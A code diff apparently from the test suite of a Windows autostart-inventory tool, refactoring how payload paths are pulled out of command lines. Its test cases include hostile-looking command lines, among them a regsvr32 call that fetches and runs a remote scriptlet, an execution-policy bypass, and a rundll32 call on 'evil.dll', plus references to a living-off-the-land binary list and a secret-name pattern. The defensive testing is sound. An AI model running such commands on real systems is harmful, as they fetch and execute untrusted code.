@@ -33,6 +33,8 @@ import subprocess
 import sys
 import time
 
+import asep_harness as ah
+
 ROOT = pathlib.Path(__file__).resolve().parent.parent
 CORE = (ROOT / 'src' / '10_core.ps1').read_text(encoding='ascii')
 INV = (ROOT / 'src' / '60_inventory.ps1').read_text(encoding='ascii')
@@ -78,11 +80,10 @@ CSV_FORMULA_RE = re.compile(ps_regex('PlCsvFormulaRe'))
 CSV_NUMBER_RE = re.compile(ps_regex('PlCsvNumberRe'))
 _m = re.search(r"-match '(\(\?i\)passw[^']*)'", INV)
 SECRET_RE = re.compile(_m.group(1))
-_e = re.search(r"\$ext = '([^']+)'", INV)
-_p = re.search(r"\$pattern = '([^']*)' \+ \$ext \+ '([^']*)' \+ \$ext \+ '([^']*)'", INV)
-PAYLOAD_RE = re.compile(_p.group(1) + _e.group(1) + _p.group(2) + _e.group(1) + _p.group(3))
-# The pattern 1.3.1 shipped: the same with unbounded runs.
-PAYLOAD_OLD_RE = re.compile(r'(?i)"([^"]+\.(?:' + _e.group(1) + r'))"|((?:[a-z]:\\|\\\\)[^\s,"]+\.(?:' + _e.group(1) + r'))(?=[\s,"]|$)')
+# The search for what a command line runs is ported in asep_harness.py; its patterns come from the source. OPEN_RES
+# are the same patterns with unbounded runs, as 1.3.1 had them.
+PAYLOAD_RES = ah.PAYLOAD_RES
+OPEN_RES = {k: re.compile(v.pattern.replace('{1,1024}', '+')) for k, v in PAYLOAD_RES.items()}
 BIDI_RE = re.compile(RULES['bidi']['re'])
 MAX_COMMAND = int(re.search(r'\$script:PlMaxCommandText = (\d+)', INV).group(1))
 SHORT_COMMAND = int(re.search(r'\$script:PlShortCommandText = (\d+)', INV).group(1))
@@ -186,18 +187,14 @@ def limit_text(text, mx):
     return text[:mx] + ' ... [{:,} more characters]'.format(len(text) - mx)
 
 
-def payload(cmd, lolbins, regex=PAYLOAD_RE):
-    """Port of the search loop of Get-PlPayloadPath (without environment expansion)."""
-    if not cmd:
-        return ''
-    text = cmd[:MAX_COMMAND]
-    for m in regex.finditer(text):
-        v = m.group(1) if m.group(1) is not None else m.group(2)
-        name = v.replace('/', '\\').rsplit('\\', 1)[-1].lower()
-        if name in lolbins:
-            continue
-        return v
-    return ''
+def payload(cmd, patterns=None):
+    """Get-PlPayloadPath, run with the given patterns, without environment expansion."""
+    saved = ah.PAYLOAD_RES
+    ah.PAYLOAD_RES = patterns or PAYLOAD_RES
+    try:
+        return ah.payload_path(cmd, {})
+    finally:
+        ah.PAYLOAD_RES = saved
 
 
 # ------------------------------------------------------------------ generated text
@@ -399,7 +396,6 @@ def check_bidi(regex=BIDI_RE):
     return bad
 
 
-LOLBINS = set(RULES['lolbins'])
 PAYLOAD_CASES = [
     'rundll32.exe C:\\Users\\Public\\evil.dll,Start', 'rundll32.exe "C:\\Program Files\\App\\lib.dll",Entry 1', 'regsvr32 /s /u /i:http://x/y.sct scrobj.dll',
     'wscript.exe //B "C:\\Users\\a\\AppData\\Roaming\\up date.vbs"', 'powershell.exe -ep bypass -File C:\\ProgramData\\run.ps1 -x 1', 'cmd.exe /c C:\\Windows\\Temp\\a.bat',
@@ -418,14 +414,14 @@ def check_payload():
     for _ in range(3000):
         cases.append(''.join(rnd.choice(parts) for _ in range(rnd.randint(1, 14))))
     for c in cases:
-        if payload(c, LOLBINS, PAYLOAD_RE) != payload(c, LOLBINS, PAYLOAD_OLD_RE):
-            bad.append('P1 the bounded pattern finds %r in %r, the 1.3.1 pattern found %r' % (payload(c, LOLBINS, PAYLOAD_RE), c[:60], payload(c, LOLBINS, PAYLOAD_OLD_RE)))
-    found = sum(1 for c in cases if payload(c, LOLBINS, PAYLOAD_RE))
+        if payload(c) != payload(c, OPEN_RES):
+            bad.append('P1 the bounded pattern finds %r in %r, the unbounded one %r' % (payload(c), c[:60], payload(c, OPEN_RES)))
+    found = sum(1 for c in cases if payload(c))
     if found < 300:
         bad.append('P1 only %d of %d generated command lines have a payload: the comparison says too little' % (found, len(cases)))
     # A path longer than the bound is not found whole; that is the price, and it is stated.
     long_path = 'C:\\' + 'd' * 1100 + '\\x.dll'
-    if payload('rundll32.exe ' + long_path + ',E', LOLBINS) == long_path:
+    if payload('rundll32.exe ' + long_path + ',E') == long_path:
         bad.append('P2 the bound of 1,024 characters is not in the pattern')
     return bad, cases[:len(PAYLOAD_CASES)]
 
@@ -453,7 +449,7 @@ def all_patterns():
             pats.append(('wmi benign', w['cmdRe']))
     for k in ('hostsVendorRe', 'rootCaBadRe', 'rootCaInspectRe', 'defaultSharesRe'):
         pats.append((k, RULES[k]))
-    pats.append(('payload', PAYLOAD_RE.pattern))
+    pats += [('payload ' + k, v.pattern) for k, v in PAYLOAD_RES.items()]
     pats.append(('secret name', SECRET_RE.pattern))
     pats.append(('csv formula', CSV_FORMULA_RE.pattern))
     pats.append(('csv number', CSV_NUMBER_RE.pattern))
@@ -543,7 +539,7 @@ def make_corpus(texts):
         'csvRows': [],
         'secret': [],
         'bidi': [{'text': t, 'expect': w, 'why': why} for t, w, why in BIDI_CASES],
-        'payload': [{'cmd': c, 'expect': payload(c, LOLBINS)} for c in PAYLOAD_CASES],
+        'payload': [{'cmd': c, 'expect': payload(c)} for c in PAYLOAD_CASES],
         'limit': [{'text': t, 'max': m, 'expect': limit_text(t, m)} for t in ('', 'abc', 'x' * 10, 'x' * 2049) for m in (3, 10, 2048)],
         'keyText': [],
     }
